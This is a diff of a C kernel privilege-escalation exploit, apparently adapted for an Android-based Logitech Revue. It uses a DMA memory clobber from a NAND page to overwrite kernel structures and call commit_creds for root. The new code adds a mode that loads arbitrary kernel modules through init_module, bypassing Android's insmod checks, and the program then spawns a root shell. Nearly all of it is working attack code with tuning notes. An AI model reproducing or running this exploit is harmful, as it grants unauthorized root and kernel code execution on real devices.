@@ -4,13 +4,7 @@
  *
  * Dan Rosenberg (dan.j.rosenberg@gmail.com)
  *
- * Fixed by Joseph Telaak:
- *  - Clear only stale/disabled IRQ bits before DMA (originals blocked DMA_DONE)
- *  - Poll for DMA_DONE instead of a fixed spin loop
- *  - All post-DMA syscalls via int 0x80 (DMA corrupts sysenter_return)
- *  - Warm page cache before exploit (mlockall fails on Android's RLIMIT_MEMLOCK)
- *  - Read vdso from /proc/self/auxv instead of parsing /proc/self/maps
- *  - Target a known-erased NAND page (single DMA only; repeated access crashes)
+ * Fixed: IRQ clear before DMA, int 0x80 only after clobber
  */
 
 #define _GNU_SOURCE
@@ -36,16 +30,6 @@
 
 /* Offset in vdso to sysenter return address */
 #define VDSO_OFFSET 0x424
-
-/*
- * NAND page whose first 4 bytes are >= 0x80000000.  An erased page
- * (all 0xFF) is ideal: addr_limit becomes 0xFFFFFFFF.
- *
- * Find candidates with scan-test (in this repo) and set the value here.
- * The page must be stable across reboots (erased pages are, since NAND
- * reads don't modify flash).
- */
-#define TARGET_PAGE 0x268c
 
 typedef int __attribute__((regparm(3))) (* _commit_creds)(unsigned long cred);
 typedef unsigned long __attribute__((regparm(3))) (* _prepare_kernel_cred)(unsigned long cred);
@@ -116,6 +100,7 @@ int fake_sys(int sys, int arg1, int arg2, int arg3)
 
 }
 
+/* Write a string using only int 0x80 (safe after clobber) */
 static void safe_write(const char *s, int len)
 {
 	fake_sys(__NR_write, 1, (int)s, len);
@@ -140,12 +125,13 @@ int getprivs(unsigned long kstack, unsigned long vdso)
 	rret = fake_sys(__NR_read, fds[0], (int)target, 36);
 
 	if (rret != 36) {
-		safe_write("[-] pipe read failed\n", 21);
+		safe_write("[D] pipe read FAILED\n", 21);
 		return -1;
 	}
 
 	safe_write("[+] restart_block overwritten\n", 30);
 
+	/* Trigger restart_syscall via int 0x80 */
 	fake_sys(__NR_restart_syscall, 0, 0, 0);
 
 	safe_write("[*] survived restart\n", 21);
@@ -154,67 +140,80 @@ int getprivs(unsigned long kstack, unsigned long vdso)
 
 }
 
-static void warm_page_cache(void)
-{
-	int fd = open("/proc/self/exe", O_RDONLY);
-	if (fd >= 0) {
-		char waste[4096];
-		while (read(fd, waste, 4096) > 0) {}
-		close(fd);
-	}
-}
-
-static unsigned long resolve_vdso(void)
-{
-	int fd;
-	unsigned long auxv[2];
-	unsigned long base = 0;
-
-	fd = open("/proc/self/auxv", O_RDONLY);
-	if (fd < 0)
-		return 0;
-
-	while (read(fd, auxv, 8) == 8) {
-		if (auxv[0] == 33) { /* AT_SYSINFO_EHDR */
-			base = auxv[1];
-			break;
-		}
-		if (auxv[0] == 32) /* AT_SYSINFO (fallback) */
-			base = auxv[1] & ~0xFFF;
-		if (auxv[0] == 0)
-			break;
-	}
-	close(fd);
-	return base;
-}
-
 int main(int argc, char * argv[])
 {
 
-	int ret;
+	int ret, i;
 	unsigned long phys, kstack, vdso;
 
-	/*
-	 * On the Revue, mlockall fails (RLIMIT_MEMLOCK ~64 KB, binary
-	 * ~1 MB).  Instead, read our own binary to populate the page
-	 * cache so no code page faults hit the NAND during the exploit.
-	 * Re-warm after the settle delay in case the kernel evicted
-	 * pages under memory pressure.
-	 */
-	mlockall(MCL_CURRENT | MCL_FUTURE);
-	warm_page_cache();
+	/* Lock all pages in RAM so demand-paging never hits NAND
+	 * during the exploit. Then wait for boot activity to settle. */
+	{
+		int ml = mlockall(MCL_CURRENT | MCL_FUTURE);
+		printf("[D] mlockall=%d e=%d\n", ml, ml < 0 ? errno : 0);
+		fflush(stdout);
+	}
 
-	printf("[*] Waiting for NAND settle...\n");
+	/* Read our entire binary to warm the page cache. mlockall
+	 * likely fails (Android RLIMIT_MEMLOCK ~64K < binary size).
+	 * This ensures NO demand paging from NAND during exploit. */
+	{
+		int exefd = open("/proc/self/exe", O_RDONLY);
+		if (exefd >= 0) {
+			char waste[4096];
+			int nb = 0;
+			while (read(exefd, waste, 4096) > 0) nb++;
+			close(exefd);
+			printf("[D] warmed %d pages\n", nb);
+		}
+		fflush(stdout);
+	}
+	printf("[D] sleeping 20s...\n");
 	fflush(stdout);
 	sleep(20);
-
-	warm_page_cache();
+	/* Re-warm after sleep (pages may have been evicted) */
+	{
+		int exefd = open("/proc/self/exe", O_RDONLY);
+		if (exefd >= 0) {
+			char waste[4096];
+			while (read(exefd, waste, 4096) > 0) {}
+			close(exefd);
+		}
+	}
+	printf("[D] awake\n");
+	fflush(stdout);
 
 	/* Resolve kernel symbols */
 	commit_creds = (_commit_creds)get_kernel_addr("commit_creds");
+	fflush(stdout);
 	prepare_kernel_cred = (_prepare_kernel_cred)get_kernel_addr("prepare_kernel_cred");
+	fflush(stdout);
 
-	vdso = resolve_vdso();
+	/* Read vdso base from /proc/self/auxv (AT_SYSINFO_EHDR=33).
+	 * Avoids fgets demand-paging crash from /proc/self/maps. */
+	{
+		int auxfd;
+		unsigned long auxv[2];
+		vdso = 0;
+
+		auxfd = open("/proc/self/auxv", O_RDONLY);
+		if (auxfd < 0) {
+			printf("[-] Failed to open auxv.\n");
+			return -1;
+		}
+		while (read(auxfd, auxv, 8) == 8) {
+			if (auxv[0] == 33) { /* AT_SYSINFO_EHDR */
+				vdso = auxv[1];
+				break;
+			}
+			if (auxv[0] == 32) { /* AT_SYSINFO (fallback) */
+				vdso = auxv[1] & ~0xFFF;
+			}
+			if (auxv[0] == 0) break;
+		}
+		close(auxfd);
+	}
+
 	if (!vdso) {
 		printf("[-] Failed to resolve vdso.\n");
 		return -1;
@@ -233,6 +232,8 @@ int main(int argc, char * argv[])
 		return -1;
 	}
 
+	printf("[D] step: kstack leak\n"); fflush(stdout);
+
 	/* Get our kernel stack base address using libkstack */
 	kstack = get_kstack();
 	printf("[*] Kernel stack found at: %lx\n", kstack);
@@ -243,29 +244,123 @@ int main(int argc, char * argv[])
 	printf("[*] Clobbering physical address %lx\n", phys);
 	fflush(stdout);
 
-	/* Allocate pipe BEFORE clobber (libc functions use SYSENTER
+	/* Allocate pipe BEFORE clobber (musl functions use SYSENTER
 	 * which dies after clobber corrupts sysenter_return) */
 	pipe(fds);
 
-	clobber(phys, TARGET_PAGE);
+	/* Page 0x268c is erased (all 0xFF) — confirmed by scan.
+	 * addr_limit becomes 0xFFFFFFFF = full kernel access.
+	 * ONE DMA only: multiple NAND controller accesses crash the box. */
+	clobber(phys, 0x268c);
 
-	/* ALL output and syscalls from here use int 0x80 only */
+	/* After DMA: only int 0x80 syscalls (SYSENTER return is corrupted).
+	 * Go straight to getprivs — no probing. */
+	safe_write("[D] post-DMA\n", 13);
 
+	/* Get root */
 	ret = getprivs(kstack, vdso);
 
+	/* Check uid via int 0x80 */
 	int uid = fake_sys(__NR_getuid32, 0, 0, 0);
 
 	if (uid == 0) {
 		safe_write("[+] Got root!\n", 14);
 
+		/* Dump capabilities from /proc/self/status for diagnostics */
+		{
+			int sfd = fake_sys(__NR_open, (int)"/proc/self/status", 0, 0);
+			if (sfd >= 0) {
+				char sbuf[1024];
+				int sn = fake_sys(__NR_read, sfd, (int)sbuf, 1023);
+				fake_sys(__NR_close, sfd, 0, 0);
+				if (sn > 0) {
+					sbuf[sn] = 0;
+					/* Find and print Cap lines */
+					int si;
+					for (si = 0; si < sn; si++) {
+						if (sbuf[si] == 'C' && si+3 < sn &&
+						    sbuf[si+1] == 'a' && sbuf[si+2] == 'p') {
+							int end = si;
+							while (end < sn && sbuf[end] != '\n') end++;
+							if (end < sn) end++;
+							safe_write(&sbuf[si], end - si);
+						}
+					}
+				}
+			}
+		}
+
 		struct { long sec; long nsec; } ts = { 2, 0 };
 		fake_sys(__NR_nanosleep, (int)&ts, 0, 0);
 
-		/*
-		 * If argv[1] was given, run it via sh -c so the caller
-		 * can pass a command without stdin (musl's CRT opens
-		 * /dev/null on fd 0 when adb closes it before exec).
-		 */
+		/* -m /path/to.ko [params]: load module via init_module(2)
+		 * directly, bypassing Android's toolbox insmod which does
+		 * its own userspace capability/uid checks. */
+		if (argc > 2 && argv[1][0] == '-' && argv[1][1] == 'm') {
+			char *ko_path = argv[2];
+			char *ko_params = (argc > 3) ? argv[3] : "";
+			char ko_buf[262144];
+
+			safe_write("[*] loading module: ", 20);
+			{
+				int plen = 0;
+				while (ko_path[plen]) plen++;
+				safe_write(ko_path, plen);
+			}
+			safe_write("\n", 1);
+
+			int kofd = fake_sys(__NR_open, (int)ko_path, 0, 0);
+			if (kofd < 0) {
+				safe_write("[-] open .ko failed\n", 20);
+				fake_sys(__NR_exit, 1, 0, 0);
+			}
+
+			int total = 0, n;
+			do {
+				n = fake_sys(__NR_read, kofd,
+					     (int)(ko_buf + total),
+					     262144 - total);
+				if (n > 0) total += n;
+			} while (n > 0 && total < 262144);
+			fake_sys(__NR_close, kofd, 0, 0);
+
+			{
+				char nb[32];
+				int ni = 0, t = total;
+				if (t == 0) { nb[ni++] = '0'; }
+				else {
+					char tmp[16]; int ti = 0;
+					while (t > 0) { tmp[ti++] = '0' + t % 10; t /= 10; }
+					while (ti > 0) nb[ni++] = tmp[--ti];
+				}
+				safe_write("[*] read ", 9);
+				safe_write(nb, ni);
+				safe_write(" bytes\n", 7);
+			}
+
+			int mr = fake_sys(128, (int)ko_buf, total, (int)ko_params);
+			if (mr == 0) {
+				safe_write("[+] module loaded\n", 18);
+			} else {
+				safe_write("[-] init_module = ", 18);
+				char eb[16]; int ei = 0;
+				int v = mr < 0 ? -mr : mr;
+				if (mr < 0) { safe_write("-", 1); }
+				if (v == 0) { eb[ei++] = '0'; }
+				else {
+					char tmp[16]; int ti = 0;
+					while (v > 0) { tmp[ti++] = '0' + v % 10; v /= 10; }
+					while (ti > 0) eb[ei++] = tmp[--ti];
+				}
+				safe_write(eb, ei);
+				safe_write("\n", 1);
+			}
+			fake_sys(__NR_exit, mr != 0 ? 1 : 0, 0, 0);
+		}
+
+		/* exec shell via int 0x80.
+		 * If argv[1] given, pass it via sh -c (musl CRT opens
+		 * /dev/null on fd 0 when adb closes it before exec). */
 		{
 			char *sh = "/system/bin/sh";
 			char *argvp[4];
